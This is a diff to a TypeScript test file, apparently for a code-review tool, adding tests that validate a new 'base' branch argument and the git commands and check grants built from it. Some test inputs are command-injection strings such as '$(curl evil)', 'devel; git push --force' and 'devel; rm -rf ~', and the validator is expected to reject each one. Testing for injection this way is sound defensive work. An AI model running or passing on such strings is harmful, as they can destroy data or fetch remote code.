@@ -116,7 +116,7 @@ test("missing, unknown and malformed args are all reported", () => {
     'arg "startAt" must be one of spec, implement, review',
     'arg "worktree" must be an absolute path',
     'missing required arg "slug"',
-    'unknown arg "typo" (known: repo, issue, slug, worktree, branch, lenses, maxRounds, seam, startAt, parent, config, engine)',
+    'unknown arg "typo" (known: repo, issue, slug, worktree, branch, base, lenses, maxRounds, seam, startAt, parent, config, engine)',
   ]);
   const resolved = crucibleResource("x").resolve({});
   assert.ok("error" in resolved && resolved.error.includes('missing required arg "config"'));
@@ -194,4 +194,58 @@ test("after a /reload, session_start restores the check grants the session's lau
       handlers.session_shutdown({}, ctx);
     }
   }
+});
+
+// ---- Base branch (seandavi/pi-crucible#63) ----------------------------------------------
+test("base is an optional arg held to a plain branch name, and never the issue branch", () => {
+  const bad = (base: unknown) => argErrors({ ...valid, base }).join();
+  assert.deepEqual(argErrors({ ...valid, base: "devel" }), []);
+  assert.deepEqual(argErrors({ ...valid, base: "RELEASE_3_22" }), []);
+  assert.deepEqual(argErrors({ ...valid, base: "release/2026.1" }), []);
+  for (const b of ["devel; git push --force", "$(curl evil)", "../main", "a..b", "-x", ".hidden", "x.lock", "x.", "a//b", "a/", " devel", "", 3]) {
+    assert.match(bad(b), /arg "base" (must be a branch name|may not contain)/, String(b));
+  }
+  assert.match(bad("x".repeat(101)), /at most 100 characters/);
+  assert.match(bad("issue-2-scaffold"), /arg "base" may not be HEAD or an issue branch/);
+  assert.match(bad("HEAD"), /arg "base" may not be HEAD or an issue branch/);
+});
+
+test("the host table names origin/<base>, and refuses a base it cannot put in a command", () => {
+  const G = "git -c core.hooksPath=/dev/null";
+  const table = hostTable(engineConfig.checks, "devel");
+  assert.equal(table["host-fetch"].command, `${G} fetch origin && ${G} rev-parse --short origin/devel`);
+  assert.equal(table["host-heads"].command, `${G} rev-parse --short origin/devel HEAD`);
+  assert.equal(table["host-diff-r0"].command, `${G} diff --no-color --no-ext-diff --no-textconv --numstat --shortstat -p origin/devel...HEAD`);
+  for (const step of Object.values(table)) assert.doesNotMatch(step.command, /origin\/main/);
+  assert.deepEqual(hostTable(engineConfig.checks), hostTable(engineConfig.checks, "main"), "main is the default");
+  assert.throws(() => hostTable([], "devel; rm -rf ~"), /base branch "devel; rm -rf ~" must be a branch name/);
+});
+
+test("checks are granted per base: a config read from origin/main grants nothing to a devel run", () => {
+  const devel = { ...valid, base: "devel" };
+  const fromMain = crucibleResource("x", RESOURCE_NAME, recorded()).resolve(devel) as Resolved;
+  assert.deepEqual(checkGrantsOf(fromMain), []);
+  const g = new CheckGrants();
+  g.record({ worktree: valid.worktree, checks: valid.config.checks, base: "devel" });
+  const fromDevel = crucibleResource("x", RESOURCE_NAME, g).resolve(devel) as Resolved;
+  assert.equal(checkGrantsOf(fromDevel).length, 2);
+  assert.ok(fromDevel.hostCommands.some((h) => h.command.endsWith("rev-parse --short origin/devel HEAD")));
+  assert.deepEqual(checkGrantsOf(crucibleResource("x", RESOURCE_NAME, g).resolve(valid)), [], "nor the other way round");
+  // Entries written before base existed mean main; one with an unusable base is skipped.
+  const restored = CheckGrants.fromEntries([
+    { type: "custom", customType: CHECK_GRANT_ENTRY, data: { worktree: valid.worktree, checks: valid.config.checks } },
+    { type: "custom", customType: CHECK_GRANT_ENTRY, data: { worktree: "/w/issue-9", checks: valid.config.checks, base: "a;b" } },
+  ]);
+  assert.equal(restored.grants(valid.worktree, valid.config.checks), true);
+  assert.equal(restored.grants(valid.worktree, valid.config.checks, "devel"), false);
+  assert.equal(restored.grants("/w/issue-9", valid.config.checks, "a;b"), false);
+});
+
+test("a grant restored from a session entry written before base existed resolves exactly as before", () => {
+  const old = CheckGrants.fromEntries([{ type: "custom", customType: CHECK_GRANT_ENTRY, data: { worktree: valid.worktree, checks: valid.config.checks } }]);
+  const explicit = new CheckGrants();
+  explicit.record({ worktree: valid.worktree, checks: valid.config.checks, base: "main" });
+  const a = crucibleResource("x", RESOURCE_NAME, old).resolve(valid);
+  assert.deepEqual(a, crucibleResource("x", RESOURCE_NAME, explicit).resolve(valid));
+  assert.equal(checkGrantsOf(a).length, 2);
 });
